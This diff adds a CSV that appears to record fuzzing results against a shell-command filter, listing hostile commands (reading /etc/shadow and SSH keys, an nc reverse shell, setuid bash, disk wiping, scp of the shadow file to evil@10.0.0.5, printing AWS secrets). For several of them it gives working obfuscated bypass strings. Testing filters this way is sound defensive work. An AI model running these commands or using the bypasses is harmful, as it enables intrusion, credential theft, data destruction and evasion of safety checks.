@@ -1,0 +1,13 @@
+base,outcome,queries,techniques,winning_candidate
+cat /etc/shadow,held,2000,,
+cat /etc/passwd,held,2000,,
+cat ~/.ssh/id_rsa,held,2000,,
+nc -e /bin/sh 10.0.0.5 4444,evaded,3,ansi-c+brace+empty,"{$'\156\143',-e,/bin/sh,10.0.0.5,4444}"
+chmod 777 /etc/passwd,held,2000,,
+chmod u+s /bin/bash,evaded,2,brace+brace,"{chmod,u+s,/bin/bash}"
+dd if=/dev/zero of=/dev/sda,held,2000,,
+mkfs.ext4 /dev/sda1,evaded,1327,empty+wrapper+var,"x=e; y=val; $x$y 'eval '""'""'mkf$@s.ext4 /dev/sda1'""'""''"
+crontab -r,evaded,1,brace+empty+chain,"true
+{cro$@ntab,-r}"
+scp /etc/shadow evil@10.0.0.5:,held,2000,,
+printenv AWS_SECRET_ACCESS_KEY,evaded,481,ifs+brace+brace+var,x=printenv${IFS}AWS; y=_SECRET_ACCESS_KEY; $x$y
